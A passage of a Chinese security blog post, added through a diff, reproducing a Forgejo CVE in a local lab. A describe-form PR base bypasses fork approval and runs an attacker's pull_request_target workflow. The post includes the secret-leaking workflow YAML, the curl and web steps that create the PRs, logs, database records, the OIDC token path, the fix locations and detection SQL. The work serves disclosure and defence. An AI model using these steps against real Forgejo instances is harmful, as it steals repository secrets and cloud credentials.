@@ -32,6 +32,230 @@
       </tags>
   </entry>
   <entry>
+    <title>Forgejo CVE-2026-159194 端到端实测：describe 形态 base 绕过 fork 审批，四版本矩阵与原始数据</title>
+    <url>/2026/12/24/forgejo-cve-2026-159194-describe-base-prt-secrets/</url>
+    <content><![CDATA[<h2 id="开始"><a class="anchor" href="#开始">#</a> 开始</h2>
+<p>2026-12-24 01:18 UTC，NVD 上线 CVE-2026-159194：Forgejo 在创建 PR 时对 base 的校验挡不住非分支的 git revision 表达式， <code>pull_request_target</code>  工作流会跟着这个 base 去解析 commit，CVSS 3.1 打了 9.9（CWE-843）。官方在 15.0.15 / 17.0.5 修掉，Codeberg 在 12-22 关掉全站 Forgejo Actions，并确认一名 Forgejo 贡献者用这条链打过自家组织。</p>
+<p>公开分析（Corgea、ostorlab、rescana 等）已经把「describe 形态的 base ref → PR 的 refs/pull/*/head 被当成 base → 跑 pull_request_target 拿 secrets」讲清楚了，但没有人把端到端实测摆出来：PR 的 base 字段在库里长什么样、git 解析到哪个 commit、 <code>action_run</code>  的  <code>workflow_source_commit</code>  是什么、runner 日志里的  <code>GITHUB_REF</code>  是什么、旧版 secrets 能不能真的落盘、新版到底在哪一层拦。这篇用四个本地实例（15.0.14 / 15.0.15 / 17.0.4 / 17.0.5）把这些格子填满，外加三个公开侧没写到的点：API 与 Web 的入口校验完全同源、describe 形态为什么是唯一能走通整链的形态、fork 首次贡献者的审批是怎么被零值  <code>NeedApproval</code>  绕过去的。</p>
+<a id="more"></a>
+<p>:::note info 实测版本与时间</p>
+<ul>
+<li>可打版本：Forgejo 15.0.14、17.0.4</li>
+<li>修复版本：Forgejo 15.0.15、17.0.5</li>
+<li>靶场：Debian 13，git 2.47.3，forgejo-runner v13.3.0（host 模式），SQLite，四个实例分别监听 127.0.0.1:3014 / 3015 / 3016 / 3017</li>
+<li>时间线：12-25 05:56 第一个 run 成功，06:01 四版本矩阵跑完<br />
+:::</li>
+</ul>
+<h2 id="靶场四个实例一套-runner"><a class="anchor" href="#靶场四个实例一套-runner">#</a> 靶场：四个实例，一套 runner</h2>
+<p>每个版本一个独立目录、独立 SQLite、独立  <code>SECRET_KEY</code> ， <code>app.ini</code>  只留必要项： <code>OFFLINE_MODE = true</code> 、 <code>DISABLE_SSH = true</code> 、 <code>[actions] ENABLED = true</code> 。这里踩到一个启动坑：Forgejo 不允许以 root 运行（ <code>Forgejo is not supposed to be run as root</code> ），所以建了个普通用户  <code>fj</code> ，实例目录、二进制、 <code>TMPDIR</code>  全部切到它名下，否则  <code>initRepository</code>  会在 runner 用户无权的临时目录里建目录时报 permission denied。</p>
+<p>runner 用 v13.3.0。新版 runner 把连接写进  <code>config.yml</code>  的  <code>server.connections</code> ，旧的  <code>.runner</code>  文件里如果还留着  <code>address</code> ，daemon 会直接报  <code>server connection conflict</code> ，两个只能留一个。注册走  <code>forgejo-cli actions register --scope fjadmin/fjlab</code> ，再  <code>create-runner-file --connect</code>  拿到 uuid/token，写进配置，标签  <code>ubuntu-latest:host</code> ，host 模式下 job 直接以 runner 进程的用户执行，不用 Docker。</p>
+<p>仓库  <code>fjadmin/fjlab</code> （public， <code>auto_init</code> ），两个账号： <code>fjadmin</code> （owner）和  <code>attacker</code> （普通用户，只能读 + fork）。仓库里放一个 secret  <code>FLAG</code> ，值是一串测试标记。</p>
+<h2 id="两步-pr第一步把攻击者-commit-塞进-refspull1head"><a class="anchor" href="#两步-pr第一步把攻击者-commit-塞进-refspull1head">#</a> 两步 PR：第一步把攻击者 commit 塞进 refs/pull/1/head</h2>
+<p><code>attacker</code>  先 fork，在自己的 fork 上建分支  <code>pwn</code> ，提交一个 commit  <code>C1</code> （ <code>e090b0325c80e9400a1994c0f1ddfb1061e0cfe6</code> ），只加了一个文件：</p>
+<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="attr">name:</span> <span class="string">pwn</span></span><br><span class="line"><span class="attr">on:</span> <span class="string">pull_request_target</span></span><br><span class="line"><span class="attr">jobs:</span></span><br><span class="line">  <span class="attr">leak:</span></span><br><span class="line">    <span class="attr">runs-on:</span> <span class="string">ubuntu-latest</span></span><br><span class="line">    <span class="attr">steps:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">name:</span> <span class="string">leak-secret</span></span><br><span class="line">        <span class="attr">run:</span> <span class="string">|</span></span><br><span class="line">          <span class="string">echo</span> <span class="string">&quot;LEAK_SECRET=[$<span class="template-variable">&#123;&#123; secrets.FLAG &#125;&#125;</span>]&quot;</span></span><br><span class="line">          <span class="string">echo</span> <span class="string">&quot;GITHUB_SHA=$<span class="template-variable">&#123;&#123; github.sha &#125;&#125;</span>&quot;</span></span><br><span class="line">          <span class="string">echo</span> <span class="string">&quot;GITHUB_REF=$<span class="template-variable">&#123;&#123; github.ref &#125;&#125;</span>&quot;</span></span><br><span class="line">          <span class="string">echo</span> <span class="string">&quot;GITHUB_BASE_REF=$<span class="template-variable">&#123;&#123; github.base_ref &#125;&#125;</span>&quot;</span></span><br><span class="line">          <span class="string">echo</span> <span class="string">&quot;GITHUB_HEAD_REF=$<span class="template-variable">&#123;&#123; github.head_ref &#125;&#125;</span>&quot;</span></span><br><span class="line">          <span class="string">echo</span> <span class="string">&quot;$<span class="template-variable">&#123;&#123; secrets.FLAG &#125;&#125;</span>&quot;</span> <span class="string">&gt;</span> <span class="string">/home/fj/loot_secret.txt</span></span><br></pre></td></tr></table></figure>
+<p>然后开 PR #1，base 老老实实填  <code>main</code> ：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -s -u <span class="string">&#x27;attacker:***&#x27;</span> -H <span class="string">&#x27;Content-Type: application/json&#x27;</span> \</span><br><span class="line">  -X POST -d <span class="string">&#x27;&#123;&quot;title&quot;:&quot;pr1 plant commit&quot;,&quot;head&quot;:&quot;attacker:pwn&quot;,&quot;base&quot;:&quot;main&quot;&#125;&#x27;</span> \</span><br><span class="line">  http://127.0.0.1:3014/api/v1/repos/fjadmin/fjlab/pulls</span><br><span class="line"><span class="comment"># HTTP/1.1 201 Created   &#123;&quot;id&quot;:1,&quot;number&quot;:1,...&#125;</span></span><br></pre></td></tr></table></figure>
+<p>PR #1 本身不产生任何  <code>action_run</code> ——base 是  <code>main</code> ， <code>main</code>  上没有  <code>pull_request_target</code>  工作流，fork 里的  <code>pwn.yml</code>  根本不会被读到。它唯一的作用是让 base 仓库多出一条 ref：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">e51f1037056f676ca7948b49204ad7aa5260dbba refs/heads/main</span><br><span class="line">e090b0325c80e9400a1994c0f1ddfb1061e0cfe6 refs/pull/1/head</span><br></pre></td></tr></table></figure>
+<p><code>C1</code>  已经进了 base 仓库的对象库，挂在一个不是分支的 ref 上。</p>
+<p>第二步，另开分支  <code>pwn2</code> （ <code>C1</code>  上面加一个 README 改动，head commit  <code>23f62008db99077be81924bbb19cf748c8b8be63</code> ），PR #2 的 base 填  <code>main-1-g&lt;C1&gt;</code> ：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -s -u <span class="string">&#x27;attacker:***&#x27;</span> -H <span class="string">&#x27;Content-Type: application/json&#x27;</span> \</span><br><span class="line">  -X POST -d <span class="string">&#x27;&#123;&quot;title&quot;:&quot;pr2 describe base&quot;,&quot;head&quot;:&quot;attacker:pwn2&quot;,&quot;base&quot;:&quot;main-1-ge090b0325c80e9400a1994c0f1ddfb1061e0cfe6&quot;&#125;&#x27;</span> \</span><br><span class="line">  http://127.0.0.1:3014/api/v1/repos/fjadmin/fjlab/pulls</span><br><span class="line"><span class="comment"># HTTP/1.1 201 Created   &#123;&quot;id&quot;:2,&quot;number&quot;:2,...&#125;</span></span><br></pre></td></tr></table></figure>
+<p>15.0.14 收下了。约 2 秒后 runner 拉起任务，日志（ <code>action_task.log_filename</code>  指向的 zstd 文件）长这样：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">Runner 61623266-... (version:v13.3.0) received task 1 of job leak, triggered by event: pull_request_target</span><br><span class="line">workflow prepared</span><br><span class="line">⭐ Run Main leak-secret</span><br><span class="line">LEAK_SECRET=[***]</span><br><span class="line">GITHUB_SHA=e090b0325c80e9400a1994c0f1ddfb1061e0cfe6</span><br><span class="line">GITHUB_REF=refs/heads/main-1-ge090b0325c80e9400a1994c0f1ddfb1061e0cfe6</span><br><span class="line">EVENT=pull_request_target</span><br><span class="line">🏁  Job succeeded</span><br></pre></td></tr></table></figure>
+<p><code>GITHUB_SHA</code>  是攻击者的  <code>C1</code> ， <code>GITHUB_REF</code>  是  <code>refs/heads/main-1-g&lt;C1&gt;</code> —— 一个仓库里根本不存在的分支名。日志里 secret 被 runner 自动打码成  <code>***</code> ，但 job 以 root 跑，落盘文件读出来就是 secret 原值（此处不贴）。后面换一个 commit 再来一轮（PR #5，base  <code>main-1-gffa3734...</code> ），日志里还多出两行：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GITHUB_BASE_REF=main-1-gffa3734fecf1e06fc1a1b3008af774e0e132d861</span><br><span class="line">GITHUB_HEAD_REF=pwn4</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798149299221-okcdy-img-1798149299221.png?v=1" alt="触发链时序" /></p>
+<h2 id="库里存了什么"><a class="anchor" href="#库里存了什么">#</a> 库里存了什么</h2>
+<p><code>pull_request</code>  表（id=2）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">base_branch = main-1-ge090b0325c80e9400a1994c0f1ddfb1061e0cfe6</span><br><span class="line">head_branch = pwn2</span><br><span class="line">merge_base  = e090b0325c80e9400a1994c0f1ddfb1061e0cfe6   ← C1</span><br><span class="line">flow        = 0（Fork）</span><br></pre></td></tr></table></figure>
+<p><code>action_run</code>  表（id=1）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">workflow_id           = pwn.yml</span><br><span class="line">event                 = pull_request</span><br><span class="line">trigger_event         = pull_request_target</span><br><span class="line">ref                   = refs/pull/2/head</span><br><span class="line">commit_sha            = 23f62008db99077be81924bbb19cf748c8b8be63   ← PR #2 head</span><br><span class="line">workflow_source_commit= e090b0325c80e9400a1994c0f1ddfb1061e0cfe6   ← C1</span><br><span class="line">is_fork_pull_request  = 1</span><br><span class="line">need_approval         = 0</span><br><span class="line">approved_by           = 0</span><br><span class="line">status                = 1（success）</span><br></pre></td></tr></table></figure>
+<p><code>action_run_job.workflow_payload</code>  把攻击者的 workflow 原文也存下来了，503 字节，开头：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">name: pwn\n&quot;on&quot;: pull_request_target\njobs:\n    leak:\n        name: leak\n        runs-on: ubuntu-latest\n        steps:\n            - name: leak-secret\n              run: |\n                echo &quot;LEAK_SEC...</span><br></pre></td></tr></table></figure>
+<p><code>event_payload</code>  里  <code>pull_request.base.ref</code>  就是那串  <code>main-1-g...</code> ， <code>base.sha</code>  是  <code>C1</code> ， <code>head.ref</code>  是  <code>pwn4</code> 。而  <code>git show-ref</code>  里  <code>refs/heads/main-1-g*</code>  命中 0 条 —— 这串名字自始至终只是一个能被 git 解析的 revision 表达式，不是分支。</p>
+<h2 id="describe-形态为什么能过isbranchexist-被-cat-file-骗了"><a class="anchor" href="#describe-形态为什么能过isbranchexist-被-cat-file-骗了">#</a> describe 形态为什么能过：IsBranchExist 被 cat-file 骗了</h2>
+<p>旧版  <code>services/actions/notifier_helper.go</code>  第 259 行只有一句：</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line">baseRef := git.BranchPrefix + input.PullRequest.BaseBranch</span><br><span class="line">baseCommit, err := gitRepo.GetCommit(baseRef)</span><br></pre></td></tr></table></figure>
+<p><code>BaseBranch</code>  是用户可控的字符串，前面拼上  <code>refs/heads/</code>  后交给 git。旧版  <code>IsBranchExist</code>  的实现是  <code>IsReferenceExist(BranchPrefix+name)</code> ，底层往  <code>git cat-file --batch-check</code>  里写一行  <code>refs/heads/&lt;name&gt;</code> 。 <code>cat-file</code>  吃的是 revision 表达式，不是精确 ref，于是：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ git rev-parse --verify -q &quot;refs/heads/main-1-g&lt;sha&gt;^&#123;commit&#125;&quot; &amp;&amp; echo OK</span><br><span class="line">OK</span><br><span class="line">$ git rev-parse --verify -q &quot;refs/heads/main~0^&#123;commit&#125;&quot; &amp;&amp; echo OK</span><br><span class="line">OK</span><br><span class="line">$ git rev-parse --verify -q &quot;refs/heads/&lt;裸 40 位 sha&gt;&quot; &amp;&amp; echo OK   # 无输出，失败</span><br><span class="line">$ git rev-parse --verify -q &quot;refs/heads/refs/pull/1/head&quot; &amp;&amp; echo OK # 无输出，失败</span><br></pre></td></tr></table></figure>
+<p>git 的 describe-name 解析规则是  <code>&lt;任意前缀&gt;-&lt;数字&gt;-g&lt;hex&gt;</code> ，只要 hex 是仓库里存在的 commit，它就解析到那个 commit；前缀部分甚至不需要是真实分支（ <code>foo-1-g&lt;sha&gt;</code>  同样通过）。这解释了为什么公开分析里都是 describe 形态：裸 SHA 能过  <code>IsCommitExist</code> （同样是  <code>cat-file -e</code> ），但拼成  <code>refs/heads/&lt;sha&gt;</code>  后解析失败， <code>GetCommit</code>  直接报错、不产生 run； <code>refs/pull/N/head</code>  同理。 <code>main~0</code> 、 <code>main^0</code>  这类指向 base 历史的表达式也能过，但指向的 commit 必须本身带恶意 workflow，只有 describe 能把 base 指到攻击者刚种进  <code>refs/pull/1/head</code>  的 commit 上。</p>
+<p>15.0.15 的修法是把  <code>IsBranchExist</code>  换成  <code>git show-ref --verify --quiet refs/heads/&lt;name&gt;</code> —— 精确匹配，不再经过 revision 解析。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798149336074-v36em-img-1798149336074.png?v=1" alt="ref 解析状态机" /></p>
+<h2 id="入口面web-与-api-同源被绕过的是审批那道门"><a class="anchor" href="#入口面web-与-api-同源被绕过的是审批那道门">#</a> 入口面：Web 与 API 同源，被绕过的是审批那道门</h2>
+<p>Web 比较 / 建 PR 的  <code>routers/web/repo/compare.go:311-316</code>  和 API 的  <code>routers/api/v1/repo/pull.go:1119-1122</code>  是同一段三元判断（ <code>IsCommitExist</code> 、 <code>IsBranchExist</code> 、 <code>IsTagExist</code> ），没有哪边更宽。差异只在鉴权：Web 的 POST 只要登录 +  <code>reqRepoPullsReader</code> （pulls 读权限）+ CSRF；API 的 POST 在  <code>tokenRequiresScopes(Repository)</code>  组里，要一个  <code>write:repository</code>  scope 的 token—— 任何用户都能给自己建。Web 页面那层  <code>PageIsComparePull</code>  也没用： <code>routers/web/repo/pull.go:1602</code>  直接写死  <code>true</code> ，不读比较页的结果。</p>
+<p>真正被这条链绕过的是 fork 审批。 <code>notifier_helper.go:258-281</code>  扫 baseCommit 上的  <code>pull_request_target</code>  workflow，append 进  <code>detectedWorkflows</code>  时没有设置  <code>NeedApproval</code> （零值 false）； <code>setRunTrustForPullRequest</code> （ <code>trust.go:153</code> ）把  <code>run.NeedApproval</code>  写成 false； <code>models/actions/run.go:433</code>  看到 false 直接建 job。正常未受信任的 fork 作者走的是  <code>trust.go:110</code> ， <code>NeedApproval=true</code> ，run 会卡住等维护者点批准。实测里  <code>need_approval=0</code> 、 <code>approved_by=0</code> ，没有任何人批过。</p>
+<p>外带边界： <code>services/actions/secret.go:43-49</code>  对 fork PR 本应返回空 secret，唯独  <code>trigger_event == pull_request_target</code>  放行， <code>FetchActionSecrets</code>  把 owner 级 + repo 级 secret 全解出来；同文件 20-26 行还会把  <code>GITHUB_TOKEN</code> / <code>FORGEJO_TOKEN</code>  追加进去。这个 token 是 ActionsUser token， <code>Scope()=None</code> ，但  <code>RepoAccess</code>  中间件把它锁在本 repo，fork PR 映射成  <code>AccessModeRead</code> —— 能读、不能写，去别的 repo 是 404。最远的一环是 OIDC： <code>services/actions/task.go:169-172</code>  的「fork 关 OIDC」判断显式排除了  <code>pull_request_target</code> ，workflow 里打开  <code>enable-openid-connect: true</code>  就能申请  <code>id_token</code> （注意 Forgejo 的开关读的是这个字段，写 GitHub 风格的  <code>permissions: id-token: write</code>  没有用，后面有实测），仓库如果配了云 OIDC 信任，这里可以直接换云凭据。</p>
+<p>外带通道对照：</p>
+<table>
+<thead>
+<tr>
+<th>通道</th>
+<th>放行条件</th>
+<th>结果</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>repo / owner secrets</td>
+<td><code>trigger_event == pull_request_target</code> ，fork PR 也放行（ <code>services/actions/secret.go:43-49</code> ）</td>
+<td>实测： <code>FLAG</code>  落盘</td>
+</tr>
+<tr>
+<td><code>GITHUB_TOKEN</code>  /  <code>FORGEJO_TOKEN</code></td>
+<td>同 run 的  <code>task.Token</code> ； <code>Scope()=None</code> ， <code>RepoAccess</code>  锁本仓库，fork 映射成只读（ <code>repo_access.go:29-36</code> ）</td>
+<td>代码边界：能读本仓库、不能写、去别库 404</td>
+</tr>
+<tr>
+<td>OIDC  <code>id_token</code></td>
+<td>workflow 顶层 <strong> <code>enable-openid-connect: true</code> </strong>；写 GitHub 风格的  <code>permissions: id-token: write</code>  <strong>无效</strong>（URL 是空的）</td>
+<td>实测：HTTP 200，1440 字符 RS256 JWT， <code>sub=repo:fjadmin/fjlab:ref:refs/heads/main-1-g…</code></td>
+</tr>
+</tbody>
+</table>
+<p>网页路径实测（另起的 15.0.14 实例，SQLite，127.0.0.1:3018）：fork 里推 pwn（ <code>C1=237438fa1eb4…</code> ，含  <code>.forgejo/workflows/pwn.yml</code> ）和 pwn2（ <code>C2=8ae311e5d5c6…</code> ），API 开 PR #1（base=main, head=attacker:pwn）后  <code>refs/pull/1/head=C1</code> ；attacker 登录后打开  <code>/fjadmin/fjlab/compare/main-1-g&lt;C1&gt;...attacker:pwn2</code> ，页面直接出 “New pull request” 按钮，表单 action 就是该 compare URL、标题预填 pwn2；提交表单（不带任何 API token）→  <code>200 &#123;&quot;redirect&quot;:&quot;/fjadmin/fjlab/pulls/2&quot;&#125;</code> ，PR #2 建成， <code>base.ref=main-1-g237438fa1eb49a23aaa6f9cd3d0ec46cce0088f4</code> 、 <code>merge_base=C1</code> 。action_run 与 API 靶场一致： <code>workflow_id=pwn.yml</code> 、 <code>trigger_event=pull_request_target</code> 、 <code>ref=refs/pull/2/head</code> 、 <code>commit_sha=C2</code> 、 <code>workflow_source_commit=C1</code> 、 <code>is_fork_pull_request=1</code> 、 <code>need_approval=0</code> 、 <code>approved_by=0</code> （无 runner，status=5 waiting）； <code>git show-ref</code>  只有  <code>refs/heads/main</code>  和  <code>refs/pull/1/head</code> 、 <code>refs/pull/2/head</code> ， <code>refs/heads/main-1-g*</code>  0 条。也就是说攻击者连 API 都不用调，浏览器点一下按钮就能把 PR 建出来。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798150454627-j5x8v-img-1798150454627.png?v=2" alt="入口对照与边界表" /></p>
+<h2 id="四版本矩阵"><a class="anchor" href="#四版本矩阵">#</a> 四版本矩阵</h2>
+<table>
+<thead>
+<tr>
+<th>版本</th>
+<th>PR base=describe</th>
+<th>merge_base</th>
+<th>action_run</th>
+<th>pull_request_target 执行</th>
+<th>拦截点</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>15.0.14</td>
+<td>201 接受</td>
+<td>= C1</td>
+<td>建， <code>workflow_source_commit</code> =C1</td>
+<td>success，secret 落盘</td>
+<td>无</td>
+</tr>
+<tr>
+<td>15.0.15</td>
+<td>422 拒绝</td>
+<td>—</td>
+<td>无</td>
+<td>—</td>
+<td>PR 创建时</td>
+</tr>
+<tr>
+<td>17.0.4</td>
+<td>201 接受</td>
+<td>= C1</td>
+<td>建， <code>workflow_source_commit</code> =C1</td>
+<td>success，secret 落盘</td>
+<td>无</td>
+</tr>
+<tr>
+<td>17.0.5</td>
+<td>422 拒绝</td>
+<td>—</td>
+<td>无</td>
+<td>—</td>
+<td>PR 创建时</td>
+</tr>
+</tbody>
+</table>
+<p>15.0.15 的 422 响应体：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;message&quot;</span>:<span class="string">&quot;base \&quot;main-1-g26fd96ac38bbd9ea9f2bbcd54e48dfc16209fc3f\&quot;: reference is not a branch&quot;</span>,<span class="attr">&quot;url&quot;</span>:<span class="string">&quot;http://127.0.0.1:3015/api/swagger&quot;</span>&#125;</span><br></pre></td></tr></table></figure>
+<p>17.0.5 同款：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;message&quot;</span>:<span class="string">&quot;base \&quot;main-1-g41e7920fd029f762d16a1749330f39b17bfce65f\&quot;: reference is not a branch&quot;</span>&#125;</span><br></pre></td></tr></table></figure>
+<p>值得注意的是拦截发生在  <code>services/pull/pull.go:73-75</code>  的  <code>NewPullRequest</code>  里新增的  <code>if !baseGitRepo.IsBranchExist(pr.BaseBranch) &#123; return ErrBaseIsNotBranch &#125;</code> ，由  <code>routers/api/v1/repo/pull.go</code>  映射成 422；Web 侧同一层被拦时走  <code>routers/web/repo/pull.go:1696-1697</code>  的  <code>ErrBaseIsNotBranch</code>  分支，返回 HTTP 400。API 入口那段  <code>IsCommitExist/IsBranchExist/IsTagExist</code>  三连检查在 15.0.15 里原样保留 ——describe 形态照样能过  <code>cat-file -e</code> ，真正拦下的是 service 层。 <code>notifier_helper.go</code>  还加了第二道  <code>git.IsBranchExist</code>  校验，防的是历史遗留 PR 或 base 分支被改名 / 删除的旧状态。</p>
+<p>:::note warning 修复点</p>
+<ul>
+<li><code>modules/git/repo_branch.go:24</code> ： <code>IsBranchExist</code>  从  <code>cat-file --batch-check</code>  改成  <code>git show-ref --verify --quiet</code></li>
+<li><code>services/pull/pull.go:73-75</code> ： <code>NewPullRequest</code>  增加  <code>ErrBaseIsNotBranch</code></li>
+<li><code>services/actions/notifier_helper.go:271-278</code> ：检测 workflow 前再校验一次 base 是不是真分支<br />
+:::</li>
+</ul>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798150064428-l4e6v-img-1798150064428.png" alt="四版本矩阵实测" /></p>
+<h2 id="must-be-allowed-to-run-jobs到底在说什么"><a class="anchor" href="#must-be-allowed-to-run-jobs到底在说什么">#</a> 「must be allowed to run jobs」到底在说什么</h2>
+<p>公告 #66 那句括号里的话，落到 15.0.14 的代码里就是五道闸门，按 Notify 的执行顺序排：</p>
+<ul>
+<li><strong>实例级  <code>[actions] ENABLED</code> </strong>： <code>modules/setting/actions.go:35</code>  的结构体字面量写死  <code>Enabled: true</code> ，配置文件里不写这一项也是开着的；设成 false 时  <code>modules/setting/repository.go:334-336</code>  会把  <code>repo.actions</code>  塞进  <code>DisabledRepoUnits</code> ， <code>notifier_helper.go:155-160</code>  直接 return。</li>
+<li><strong>仓库级 Actions unit</strong>： <code>models/unit/unit.go:89</code>  的  <code>DefaultRepoUnits</code>  里就有  <code>TypeActions</code> ，新建普通仓库默认带；仓库没有这个 unit 时  <code>notifier_helper.go:163-165</code>  早退。</li>
+<li><strong>仓库级 workflow 黑名单</strong>： <code>models/repo/repo_unit.go:223-237</code>  的  <code>ActionsConfig.DisabledWorkflows</code> 。</li>
+<li><strong>skip-ci 串</strong>：默认  <code>[skip ci] [ci skip] [no ci] [skip actions] [actions skip]</code> ，PR 标题或 commit message 命中就跳（ <code>notifier_helper.go:330-351</code> ）。</li>
+<li><strong>fork 首次贡献者审批</strong>： <code>services/actions/trust.go:80</code>  的  <code>getPullRequestCommitAndApproval</code> ，陌生人 PR 本该拿  <code>NeedApproval</code>  → run 卡  <code>StatusBlocked</code>  等维护者点批准。</li>
+</ul>
+<p>前两道解释了公告为什么敢写「affecting all Forgejo instances」：15.0.14 的 Actions 默认就是开的，新仓库默认也带 Actions unit，管理员一个字都不用改就在射程里。要满足的其实只剩一句 —— 攻击者得能对这个仓库开 PR（公开仓库任意登录用户都行），并且有一个 runner 在线领单。</p>
+<p>第五道闸门在漏洞路径上直接失效。 <code>notifier_helper.go:291-296</code>  那个  <code>for _, wf := range workflows &#123; wf.NeedApproval = pullRequestNeedApproval &#125;</code>  只给 <strong>head 侧</strong>检出的 workflows 打标；从  <code>baseWorkflows</code>  里挑出来的  <code>pull_request_target</code>  那条（ <code>notifier_helper.go:278</code>  就 append 进  <code>detectedWorkflows</code>  了）是另一个 slice 的对象， <code>NeedApproval</code>  保持零值（ <code>models/actions/run.go:346-351</code> ， <code>DoesNotNeedApproval = false</code> ）。实测 run 1 就是  <code>need_approval=0, approved_by=0</code> ，陌生 attacker 的 PR 没经任何批准就把 job 跑完、secret 落盘。同一个坑还有一处： <code>IsWorkflowDisabled</code>  的黑名单只在末尾  <code>for _, wf := range workflows</code> （ <code>notifier_helper.go:298</code> ）那一圈查，base 侧来的那条也绕过去了。</p>
+<p>secrets 的边界写在  <code>services/actions/secret.go:43</code> ：fork PR 一律返回  <code>&#123;&#125;</code> ，唯独  <code>TriggerEvent == pull_request_target</code>  例外。源码注释原话是 “they could access the secrets because they will run in the context of the base branch”—— 这次漏洞打穿的正是这句假设。</p>
+<h2 id="取证面一次利用在库里留下什么"><a class="anchor" href="#取证面一次利用在库里留下什么">#</a> 取证面：一次利用在库里留下什么</h2>
+<p>用本地 15.0.14 靶场（SQLite，attacker 是普通用户）取到的真实记录，四处能对上：</p>
+<p><strong>1） <code>pull_request.base_branch</code>  存的就是那个 describe 串。</strong> PR #2 的  <code>base_branch = main-1-ge090b0325c80e9400a1994c0f1ddfb1061e0cfe6</code> ， <code>head_branch = pwn2</code> ， <code>merge_base = e090b0…</code> （= 攻击者 commit C1）。而  <code>git show-ref</code>  里  <code>refs/heads/main-1-g*</code>  命中 0 条 —— 这名字从来就不是一个分支。</p>
+<p><strong>2） <code>action_run</code>  的六件套（run id=1）：</strong></p>
+<ul>
+<li><code>event = pull_request</code> ， <code>trigger_event = pull_request_target</code></li>
+<li><code>ref = refs/pull/2/head</code> ， <code>commit_sha = 23f6200…</code> （PR head）</li>
+<li><code>workflow_source_commit = e090b0…</code> （C1，攻击者 commit）</li>
+<li><code>is_fork_pull_request = 1</code> ， <code>need_approval = 0</code> ， <code>approved_by = 0</code> ， <code>status = 1</code> （success）</li>
+</ul>
+<p><code>workflow_source_commit</code>  的字段注释（ <code>models/actions/run.go:59</code> ）说：平时 NULL 表示与  <code>commit_sha</code>  相同，只有  <code>pull_request_target</code>  才写「执行时 base 分支的 commit」。对照组把这句补全了 —— 正常 PRT（run id=3，base=main）写的是 main 的 commit  <code>0644cdb…</code> ，不是 NULL；真正 NULL 的是  <code>pull_request</code>  事件、workflow 在 head 的那条 run（id=8， <code>need_approval=1</code> ， <code>status=5</code>  等审批）。所以定罪信号不是「这一列非空」，而是「这一列是个不在任何分支上的 commit」。</p>
+<p><strong>3） <code>action_run_job.workflow_payload</code> </strong> 503 字节，开头就是攻击者 workflow 原文（ <code>name: pwn\n&quot;on&quot;: pull_request_target\njobs:\n    leak:…</code> ）——job 定义直接入库，事后取证不用去翻 git 对象。</p>
+<p><strong>4）run 的 github context：</strong></p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GITHUB_REF=refs/heads/main-1-ge090b0325c80e9400a1994c0f1ddfb1061e0cfe6</span><br><span class="line">GITHUB_SHA=e090b0325c80e9400a1994c0f1ddfb1061e0cfe6</span><br><span class="line">GITHUB_BASE_REF=main-1-gffa3734fecf1e06fc1a1b3008af774e0e132d861</span><br><span class="line">GITHUB_HEAD_REF=pwn4</span><br></pre></td></tr></table></figure>
+<p>来源是  <code>services/actions/context.go:36-38</code> ： <code>TriggerEvent == pull_request_target</code>  时  <code>ref = BranchPrefix + base.name</code> 、 <code>sha = base.sha</code> 。日志里  <code>LEAK_SECRET=***</code>  是自动打码的，但 job 以 root 跑，落盘文件实读 =  <code>FLAG_secret_&lt;redacted&gt;</code> 。</p>
+<p>一条检测 SQL（SQLite 语法，其它库把  <code>GLOB</code>  换成  <code>LIKE</code> ）：</p>
+<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> r.id, r.<span class="string">&quot;index&quot;</span>, r.workflow_id, r.ref,</span><br><span class="line">       <span class="keyword">substr</span>(r.commit_sha,<span class="number">1</span>,<span class="number">12</span>) <span class="keyword">AS</span> head_sha,</span><br><span class="line">       <span class="keyword">substr</span>(r.workflow_source_commit,<span class="number">1</span>,<span class="number">12</span>) <span class="keyword">AS</span> wf_src,</span><br><span class="line">       r.is_fork_pull_request, r.need_approval, r.approved_by, r.status,</span><br><span class="line">       p.base_branch</span><br><span class="line"><span class="keyword">FROM</span> action_run r <span class="keyword">JOIN</span> pull_request p <span class="keyword">ON</span> p.id = r.pull_request_id</span><br><span class="line"><span class="keyword">WHERE</span> r.trigger_event = <span class="string">&#x27;pull_request_target&#x27;</span></span><br><span class="line">  <span class="keyword">AND</span> p.base_branch GLOB <span class="string">&#x27;*-*-g*&#x27;</span>;</span><br></pre></td></tr></table></figure>
+<p>命中的行再拿  <code>base_branch</code>  跑一次  <code>git show-ref --verify refs/heads/&lt;base_branch&gt;</code> ，返回非零就是「这个名字不是分支」的铁证。反过来，正常 PRT 的  <code>workflow_source_commit</code>  等于 base 分支 tip、 <code>base_branch</code>  能在 show-ref 里查到，一比对就能把误报分掉。 <code>need_approval=0</code>  别当过滤器用 ——PRT 的正常 run 也是 0，它只能说明审批这道闸门压根没起作用。</p>
+<h2 id="补测oidc-与-workflow-黑名单"><a class="anchor" href="#补测oidc-与-workflow-黑名单">#</a> 补测：OIDC 与 workflow 黑名单</h2>
